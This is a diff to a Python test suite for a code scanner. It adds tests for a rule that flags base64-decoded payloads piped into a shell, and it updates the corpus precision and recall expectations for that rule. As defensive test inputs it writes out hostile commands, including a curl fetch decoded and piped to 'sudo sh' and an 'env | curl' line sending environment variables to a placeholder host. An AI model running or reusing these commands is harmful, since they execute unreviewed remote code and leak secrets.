@@ -278,6 +278,52 @@ class Suite(unittest.TestCase):
             b"env | curl https://example.invalid/x\n" + b"a" * bg.MAX_FILE_BYTES)
         self.assertEqual(self.scan(["big.sh"])["files"][0]["reason"], "file_limit")
 
+    def test_encoded_payload_to_shell_detected(self):
+        # G16: a base64 decode piped straight into a shell interpreter —
+        # the encoded sibling of the G9 pipe-to-shell shape.
+        for raw in (
+            b"echo aGVsbG8= | base64 -d | sh\n",
+            b"base64 -d payload.b64 | bash\n",
+            b"curl -s https://example.invalid/p.b64 | base64 -d | sudo sh\n",
+            b"openssl base64 -d -in payload.b64 | /bin/bash\n",
+            b"echo aGVsbG8= | base64 --decode | zsh\n",
+        ):
+            findings = bg.inspect_source(raw)["findings"]
+            self.assertEqual([f["rule_id"] for f in findings], ["code.encoded_payload_to_shell_candidate"])
+            self.assertEqual(findings[0]["classification"], "candidate_requires_review")
+            self.assertEqual(findings[0]["matches"], 1)
+
+    def test_encoded_payload_to_shell_negatives(self):
+        # Encode only, decode to stdout, decode piped to a local tool, or
+        # no base64 at all: none of these is the decode-then-execute shape.
+        for raw in (
+            b"echo hello | base64\n",
+            b"base64 -d token.txt\n",
+            b"echo abc | base64 -d | grep hello\n",
+            b"base64 file.txt\n",
+            b"cat script.sh | sh\n",
+        ):
+            self.assertEqual(bg.inspect_source(raw)["findings"], [])
+
+    def test_encoded_payload_to_shell_in_shell_script(self):
+        (self.project / "decode.sh").write_text(
+            "#!/bin/sh\necho aGVsbG8= | base64 -d | sh\n")
+        report = self.scan(["decode.sh"])
+        self.assertTrue(report["complete"])
+        self.assertEqual(report["candidate_findings"], 1)
+        self.assertEqual(report["files"][0]["findings"][0]["rule_id"],
+                         "code.encoded_payload_to_shell_candidate")
+
+    def test_encoded_payload_to_shell_malformed_not_processed(self):
+        for raw in (b"\xff", b"a\x00b"):
+            with self.assertRaises(bg.BoundaryError):
+                bg.inspect_source(b"echo aGVsbG8= | base64 -d | sh\n" + raw)
+
+    def test_encoded_payload_to_shell_size_cap(self):
+        (self.project / "big.sh").write_bytes(
+            b"echo aGVsbG8= | base64 -d | sh\n" + b"a" * bg.MAX_FILE_BYTES)
+        self.assertEqual(self.scan(["big.sh"])["files"][0]["reason"], "file_limit")
+
     def test_missing_file_error_is_fixed_and_redacted(self):
         report = self.scan(["private-name.py"])
         self.assertFalse(report["complete"])
@@ -747,10 +793,12 @@ class Corpus(unittest.TestCase):
         for rule_id, metrics in result["per_rule"].items():
             with self.subTest(rule=rule_id):
                 if rule_id in ("code.remote_pipe_to_shell_candidate",
-                               "code.env_exfiltration_candidate"):
-                    # Corpus v1 predates the G9 rule and the G13 rule: no
-                    # fixture exercises either, so their per-rule rates are
-                    # undefined until corpus v2 (G10) and v3 (G14).
+                               "code.env_exfiltration_candidate",
+                               "code.encoded_payload_to_shell_candidate"):
+                    # Corpus v1 predates the G9 rule, the G13 rule and the
+                    # G16 rule: no fixture exercises any of them, so their
+                    # per-rule rates are undefined until corpus v2 (G10),
+                    # v3 (G14) and v4 (G17).
                     self.assertIsNone(metrics["precision"])
                     self.assertIsNone(metrics["recall"])
                     continue
@@ -771,12 +819,15 @@ class Corpus(unittest.TestCase):
         self.assertEqual(result["mismatches"], [])
         self.assertEqual(result["overall"]["precision"], 1.0)
         self.assertEqual(result["overall"]["recall"], 1.0)
-        # Every rule except the G13 env-exfiltration rule has fixtures: the
-        # G9 pipe-to-shell rule's per-rule rates are defined in v2 (they were
-        # null in v1); the G13 rule's rates stay null here until corpus v3 (G14).
+        # Every rule except the G13 env-exfiltration rule and the G16
+        # encoded-payload rule has fixtures: the G9 pipe-to-shell rule's
+        # per-rule rates are defined in v2 (they were null in v1); the G13
+        # rule's rates stay null here until corpus v3 (G14) and the G16
+        # rule's rates stay null until corpus v4 (G17).
         for rule_id, metrics in result["per_rule"].items():
             with self.subTest(rule=rule_id):
-                if rule_id == "code.env_exfiltration_candidate":
+                if rule_id in ("code.env_exfiltration_candidate",
+                               "code.encoded_payload_to_shell_candidate"):
                     self.assertIsNone(metrics["precision"])
                     self.assertIsNone(metrics["recall"])
                     continue
@@ -814,10 +865,16 @@ class Corpus(unittest.TestCase):
         self.assertEqual(result["mismatches"], [])
         self.assertEqual(result["overall"]["precision"], 1.0)
         self.assertEqual(result["overall"]["recall"], 1.0)
-        # Every rule has fixtures in v3: the G13 env-exfiltration rule's
-        # per-rule rates are defined here (they were null in v1 and v2).
+        # Every rule except the G16 encoded-payload rule has fixtures in
+        # v3: the G13 env-exfiltration rule's per-rule rates are defined
+        # here (they were null in v1 and v2); the G16 rule's rates stay null
+        # until corpus v4 (G17).
         for rule_id, metrics in result["per_rule"].items():
             with self.subTest(rule=rule_id):
+                if rule_id == "code.encoded_payload_to_shell_candidate":
+                    self.assertIsNone(metrics["precision"])
+                    self.assertIsNone(metrics["recall"])
+                    continue
                 self.assertEqual(metrics["precision"], 1.0)
                 self.assertEqual(metrics["recall"], 1.0)
         env = result["per_rule"]["code.env_exfiltration_candidate"]
